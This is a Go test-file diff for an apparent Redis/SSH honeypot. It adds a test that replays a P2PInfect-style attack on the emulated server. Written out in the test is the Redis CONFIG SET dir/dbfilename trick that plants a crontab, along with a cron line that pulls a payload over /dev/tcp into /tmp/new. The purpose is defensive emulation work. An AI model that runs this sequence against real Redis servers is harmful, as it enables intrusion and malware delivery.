@@ -16,6 +16,7 @@ import (
 	"github.com/tstromberg/confuSSHion/pkg/env/ubuntuamd64"
 	"github.com/tstromberg/confuSSHion/pkg/holodeck"
 	"github.com/tstromberg/confuSSHion/pkg/store"
+	"github.com/tstromberg/confuSSHion/pkg/vfs"
 )
 
 // TestRedisDecoy plants a cron job the way Redis botnets do against the
@@ -90,9 +91,6 @@ func TestRedisDecoy(t *testing.T) {
 	if data, err := h.ReadOverlayFile(ctx, "127.0.0.1:1", "root", "/var/spool/cron/crontabs/root"); err != nil || !strings.Contains(string(data), job) {
 		t.Errorf("crontab = %q, %v", data, err)
 	}
-	if data, err := h.ReadOverlayFile(ctx, "127.0.0.1:1", "root", "/tmp/.redis_ran"); err != nil || string(data) != "planted\n" {
-		t.Errorf("job output = %q, %v", data, err)
-	}
 	mu.Lock()
 	if _, ok := uploaded["/var/spool/cron/crontabs/root"]; !ok {
 		t.Errorf("planted crontab not uploaded; uploads = %q", uploaded)
@@ -120,6 +118,10 @@ func TestRedisDecoy(t *testing.T) {
 	if len(sessions) != 1 || sessions[0].AuthMethod != "redis/default" {
 		t.Fatalf("sessions = %+v", sessions)
 	}
+	// The job runs in the background; the session ends once it has.
+	if data, err := h.ReadOverlayFile(ctx, "127.0.0.1:1", "root", "/tmp/.redis_ran"); err != nil || string(data) != "planted\n" {
+		t.Errorf("job output = %q, %v", data, err)
+	}
 	events, err := st.ListEvents(ctx, sessions[0].SID)
 	if err != nil {
 		t.Fatal(err)
@@ -132,9 +134,77 @@ func TestRedisDecoy(t *testing.T) {
 			transcript += ev.Output
 		}
 	}
-	if !strings.Contains(transcript, "CONFIG SET dbfilename root\n-- OK\n") || !strings.Contains(strings.Join(kinds, ","), "rce,cmd") ||
+	rce := slices.Index(kinds, "rce")
+	if !strings.Contains(transcript, "CONFIG SET dbfilename root\n-- OK\n") || rce < 0 || slices.Index(kinds, "cmd") < rce ||
 		!slices.Contains(kinds, "redis-payload") || !slices.Contains(kinds, "redis-replicaof") {
 		t.Errorf("events %q, transcript:\n%s", kinds, transcript)
+	}
+}
+
+// TestRedisCronDropperOnReturnVisits replays a P2PInfect node that comes back
+// until full copies of its payload would overflow its overlay: the planted
+// job must still fetch the payload over /dev/tcp and store it.
+func TestRedisCronDropperOnReturnVisits(t *testing.T) {
+	ctx := t.Context()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer st.Close() //nolint:errcheck // in-memory store
+	persona, err := ubuntuamd64.New(nil, ubuntuamd64.Config{Hostname: "ml-node-01"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	h := holodeck.New(holodeck.Config{Store: st, Env: persona, Net: loopbackDialer{}})
+
+	payload := bytes.Repeat([]byte("p2pinfect"), 100_000)
+	fsys := h.OverlayFS(ctx, "127.0.0.1:1", "root")
+	for i := range vfs.MaxBytes/len(payload) + 1 {
+		if err := fsys.WriteFile("/tmp/old"+strconv.Itoa(i), bytes.Clone(payload), 0o755, false); err != nil {
+			t.Fatalf("earlier visit %d: %v", i, err)
+		}
+	}
+
+	peer, err := (&net.ListenConfig{}).Listen(ctx, "tcp", "127.0.0.1:0")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer peer.Close() //nolint:errcheck // test
+	go func() {
+		c, err := peer.Accept()
+		if err != nil {
+			return
+		}
+		defer c.Close()                                        //nolint:errcheck // test
+		_, _ = io.ReadFull(c, make([]byte, len("GET /linux"))) //nolint:errcheck // the payload is sent either way
+		_, _ = c.Write(payload)                                //nolint:errcheck // checked by what lands
+	}()
+
+	addr := &net.TCPAddr{IP: net.IPv4(127, 0, 0, 1), Port: 40000}
+	client, server := newBufferedPipe(addr, addr)
+	done := make(chan struct{})
+	go func() {
+		defer close(done)
+		serveRedis(ctx, h, loopbackDialer{}, server)
+	}()
+	_, port, _ := net.SplitHostPort(peer.Addr().String()) //nolint:errcheck // a listener's address
+	r := bufio.NewReader(client)
+	for _, line := range []string{
+		`set x "\n* * * * * if ! ps | grep -v grep | grep -q new;then exec 6<>/dev/tcp/127.0.0.1/` + port +
+			` && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/new ;fi\n"`,
+		"config set dir /var/spool/cron/crontabs", "config set dbfilename root", "save",
+	} {
+		if _, err := client.Write([]byte(line + "\r\n")); err != nil {
+			t.Fatal(err)
+		}
+		if rep, err := readRedisReply(r); err != nil || rep != "+OK" {
+			t.Fatalf("%q => %q, %v", line, rep, err)
+		}
+	}
+	client.Close() //nolint:errcheck // done
+	<-done
+	if data, err := fsys.ReadFile("/tmp/new"); err != nil || !bytes.Equal(data, payload) {
+		t.Errorf("/tmp/new = %d bytes, %v; want the %d-byte payload", len(data), err, len(payload))
 	}
 }
 
